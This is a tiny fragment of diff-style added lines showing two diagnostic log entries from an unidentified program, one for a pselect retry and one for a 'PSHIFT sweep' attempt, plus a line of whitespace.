+[*] pselect returned attempt=2/8 ret=0 errno=0 calls=1 success=1 delay=30000
+[-] PSHIFT sweep attempt=2/8 shift=-4 calls=1 success=1 enforce=1
+                                                                                                                                                                                  
